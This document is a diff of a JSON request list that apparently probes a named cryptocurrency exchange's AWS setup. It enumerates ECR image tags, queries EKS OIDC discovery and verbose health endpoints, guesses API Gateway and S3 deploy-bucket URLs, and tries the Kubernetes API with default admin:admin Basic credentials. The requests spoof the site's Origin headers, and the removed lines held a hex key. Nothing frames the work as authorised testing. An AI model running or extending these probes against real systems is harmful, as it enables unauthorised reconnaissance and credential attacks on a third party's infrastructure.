@@ -1,24 +1,101 @@
 {
- "id": "r8-siwe6-1798174616",
+ "id": "r8-c6probe2-1798174871",
  "items": [
   {
-   "name": "ev_dot_api_single",
-   "type": "siwe",
-   "host": "api.swapuz.com",
-   "key": "94ced9e1630b857f7d0e36b0e6972887dcff7d80c89eb9506a93157a3fe9929e",
+   "name": "ecr_v2",
+   "method": "GET",
+   "url": "https://106934875688.dkr.ecr.eu-west-1.amazonaws.com/v2/",
    "headers": {
     "Accept": "application/json, text/plain, */*",
     "Accept-Language": "en-US,en;q=0.9",
     "Origin": "https://swapuz.com",
-    "Referer": "https://swapuz.com/",
-    "X-Requested-With": "XMLHttpRequest"
+    "Referer": "https://swapuz.com/"
+   }
+  },
+  {
+   "name": "ecr_swapuz_tags",
+   "method": "GET",
+   "url": "https://106934875688.dkr.ecr.eu-west-1.amazonaws.com/v2/swapuz/tags/list",
+   "headers": {
+    "Accept": "application/json, text/plain, */*",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Origin": "https://swapuz.com",
+    "Referer": "https://swapuz.com/"
+   }
+  },
+  {
+   "name": "ecr_api_swapuz_tags",
+   "method": "GET",
+   "url": "https://106934875688.dkr.ecr.eu-west-1.amazonaws.com/v2/api_swapuz/tags/list",
+   "headers": {
+    "Accept": "application/json, text/plain, */*",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Origin": "https://swapuz.com",
+    "Referer": "https://swapuz.com/"
+   }
+  },
+  {
+   "name": "oidc_hash_discovery",
+   "method": "GET",
+   "url": "https://oidc.eks.eu-west-1.amazonaws.com/id/2450ba8271f1b76503f30a35b6e70fbc/.well-known/openid-configuration",
+   "headers": {
+    "Accept": "application/json, text/plain, */*",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Origin": "https://swapuz.com",
+    "Referer": "https://swapuz.com/"
+   }
+  },
+  {
+   "name": "oidc_root_discovery",
+   "method": "GET",
+   "url": "https://oidc.eks.eu-west-1.amazonaws.com/.well-known/openid-configuration",
+   "headers": {
+    "Accept": "application/json, text/plain, */*",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Origin": "https://swapuz.com",
+    "Referer": "https://swapuz.com/"
+   }
+  },
+  {
+   "name": "apigw_swapuz_guess",
+   "method": "GET",
+   "url": "https://swapuz.execute-api.eu-west-1.amazonaws.com/",
+   "headers": {
+    "Accept": "application/json, text/plain, */*",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Origin": "https://swapuz.com",
+    "Referer": "https://swapuz.com/"
+   }
+  },
+  {
+   "name": "k8s_verbose_runner",
+   "method": "GET",
+   "url": "https://2450ba8271f1b76503f30a35b6e70fbc.gr7.eu-west-1.eks.amazonaws.com/healthz?verbose",
+   "headers": {
+    "Accept": "*/*"
    },
-   "bodies": [
-    {
-     "name": "ev_dot",
-     "uescape_chars": "."
-    }
-   ]
+   "timeout": 12
+  },
+  {
+   "name": "k8s_basic_auth",
+   "method": "GET",
+   "url": "https://2450ba8271f1b76503f30a35b6e70fbc.gr7.eu-west-1.eks.amazonaws.com/api",
+   "headers": {
+    "Accept": "application/json",
+    "Authorization": "Basic YWRtaW46YWRtaW4="
+   },
+   "timeout": 12
+  },
+  {
+   "name": "s3_deploy_list",
+   "method": "GET",
+   "url": "https://s3.eu-west-1.amazonaws.com/swapuz-deploy?list-type=2",
+   "headers": {
+    "Accept": "application/json, text/plain, */*",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Origin": "https://swapuz.com",
+    "Referer": "https://swapuz.com/"
+   }
   }
  ]
 }
